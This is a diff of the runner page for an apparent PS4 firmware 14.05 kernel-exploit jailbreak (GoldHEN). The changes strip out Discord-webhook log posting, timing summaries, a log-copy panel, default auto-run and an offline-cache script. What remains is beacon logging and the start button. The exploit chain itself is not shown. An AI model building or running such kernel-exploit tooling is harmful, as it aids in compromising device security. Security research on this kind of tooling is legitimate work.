-    var batch = rawLines.slice(__hookLastIdx).join("\n");
-    __hookLastIdx = rawLines.length;
-    if (batch.length > 1900) batch = batch.slice(-1900);
-    __hookMsgN++;
-    __hookPost("**[heartbeat #" + __hookMsgN + " — attempt " + (window.__kexAttempt || 1) + "]**\n```\n" + batch + "\n```");
-  }
-  function __hookStart() {
-    if (!__hookUrl) return;
-    __hookMsgN = 0;
-    __hookLastIdx = 0;
-    __hookPost("**PS4 14.05 — STARTED — attempt " + (window.__kexAttempt || 1) + "**");
-    if (__hookTimer) clearInterval(__hookTimer);
-    __hookTimer = setInterval(__hookFlush, 8000);
-  }
-  function __hookStop(reason) {
-    if (__hookTimer) { clearInterval(__hookTimer); __hookTimer = null; }
-    __hookFlush();
-    __hookMsgN++;
-    var sum = "";
-    var pkeys = Object.keys(__phases);
-    for (var si = 0; si < pkeys.length; si++) sum += pkeys[si] + ": " + (__phases[pkeys[si]] / 1000).toFixed(3) + "s\n";
-    __hookPost("**PS4 14.05 — " + reason + " — attempt " + (window.__kexAttempt || 1) + "**\n```\n" + sum + "```");
-  }
   function sendTail(reason) {
     try {
       var txt = "KEX14 " + reason + " attempt=" + (window.__kexAttempt || 1) + "\n" + lines.join("\n") + "\n";
       if (navigator.sendBeacon) navigator.sendBeacon("/result", txt);
     } catch (e) {}
-    __hookStop(reason);
   }
   function statusFor(tag, detail) {
     var s = tag + " " + (detail || "");
@@ -2078,38 +1820,15 @@ document.getElementById("b").onclick=__go;
     try {
       if (origPlog) origPlog(tag, detail);
     } catch (e) {}
-    var ts = __t0 ? (Date.now() - __t0) : 0;
-    var prefix = "[" + (ts / 1000).toFixed(3) + "s] ";
     var text = String(tag || "") + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
-    var tagged = prefix + text;
-    rawLines.push(tagged);
-    addLine(tagged);
-    var ph = String(tag || "");
-    if (ph && ph.indexOf("X1408S-") === 0) {
-      var key = ph.replace("X1408S-", "");
-      if (!__phases[key]) __phases[key] = ts;
-    }
+    addLine(text);
     try { if (navigator.sendBeacon) navigator.sendBeacon("/result", text + "\n"); } catch (e) {}
     try { statusFor(String(tag || ""), detail); } catch (e) {}
-    if (!sentDone && ph === "X1408S-DONE") {
+    if (!sentDone && String(tag || "") === "X1408S-DONE") {
       sentDone = true;
-      var sum = "\n=== TIMING SUMMARY ===\n";
-      var pkeys = Object.keys(__phases);
-      for (var si = 0; si < pkeys.length; si++) sum += pkeys[si] + ": " + (__phases[pkeys[si]] / 1000).toFixed(3) + "s\n";
-      sum += "TOTAL: " + (ts / 1000).toFixed(3) + "s\n";
-      rawLines.push(sum);
-      addLine(sum, "ok");
       sendTail("DONE");
     }
-    if (ph === "X1408S-RETRY") {
-      var rsum = "\n=== RETRY SUMMARY ===\n";
-      var rpkeys = Object.keys(__phases);
-      for (var ri = 0; ri < rpkeys.length; ri++) rsum += rpkeys[ri] + ": " + (__phases[rpkeys[ri]] / 1000).toFixed(3) + "s\n";
-      rsum += "FAILED AT: " + (ts / 1000).toFixed(3) + "s\n";
-      rawLines.push(rsum);
-      addLine(rsum, "bad");
-      sendTail("RETRY");
-    }
+    if (String(tag || "") === "X1408S-RETRY") sendTail("RETRY");
   };
 
   // Preserve the retry counter across the page's own reload.
@@ -2122,33 +1841,11 @@ document.getElementById("b").onclick=__go;
   addLine("MANSOOR0X  //  PS4 14.05  //  GoldHEN", "dim");
   addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
   addLine("MANSOOR0X  press START to run", "dim");
-  if (__hookUrl) addLine("WEBHOOK  connected — logs will auto-send to Discord", "ok");
-  else addLine("WEBHOOK  not set — add ?hook=YOUR_DISCORD_WEBHOOK_URL to enable", "dim");
 
   if (btn) {
     btn.addEventListener("click", function () {
-      __t0 = Date.now();
-      __phases = {};
-      rawLines = [];
-      __hookStart();
       setSt("RUN", "run");
-      addLine("[0.000s] KEX  ROOT pressed - wait, do not close or reload", "warn");
-      rawLines.push("[0.000s] KEX  ROOT pressed");
-    });
-  }
-  if (copyBtn) {
-    copyBtn.addEventListener("click", function () {
-      if (logDump && logText) {
-        logText.value = rawLines.join("\n");
-        logDump.style.display = "block";
-        logText.focus();
-        try { logText.select(); } catch (e) {}
-      }
-    });
-  }
-  if (logClose) {
-    logClose.addEventListener("click", function () {
-      if (logDump) logDump.style.display = "none";
+      addLine("KEX  ROOT pressed - wait, do not close or reload", "warn");
     });
   }
   window.addEventListener("error", function (e) {
@@ -2159,32 +1856,9 @@ document.getElementById("b").onclick=__go;
     sendTail("PAGEHIDE");
   });
   try {
-    // Auto-run by default. Add ?auto=0 to keep manual START mode.
-    if (!/[?&]auto=0(?:&|$)/.test(location.search || "")) {
-      setTimeout(function () {
-        try { if (btn && !btn.disabled) btn.click(); } catch (e) {}
-      }, 700);
-    }
+    if (/[?&]auto=1/.test(location.search || "")) setTimeout(function () { try { if (btn) btn.click(); } catch (e) {} }, 80);
   } catch (e) {}
 })();
 </script>
-
-<script>
-(function(){
-  var el=document.getElementById("cache-state");
-  function say(t){if(el)el.textContent=t;}
-  if(!window.applicationCache){say("OFFLINE CACHE · NOT SUPPORTED");return;}
-  var ac=window.applicationCache;
-  function ready(){say("OFFLINE CACHE · READY");}
-  ac.addEventListener("cached",ready,false);
-  ac.addEventListener("updateready",function(){say("OFFLINE CACHE · UPDATED");try{ac.swapCache();}catch(e){}},false);
-  ac.addEventListener("checking",function(){say("OFFLINE CACHE · CHECKING");},false);
-  ac.addEventListener("downloading",function(){say("OFFLINE CACHE · DOWNLOADING");},false);
-  ac.addEventListener("progress",function(e){if(e.lengthComputable)say("OFFLINE CACHE · "+Math.round(e.loaded/e.total*100)+"%");},false);
-  ac.addEventListener("error",function(){say("OFFLINE CACHE · CACHE ERROR");},false);
-  if(ac.status===1||ac.status===4)ready();
-})();
-</script>
-
 </body>
 </html>
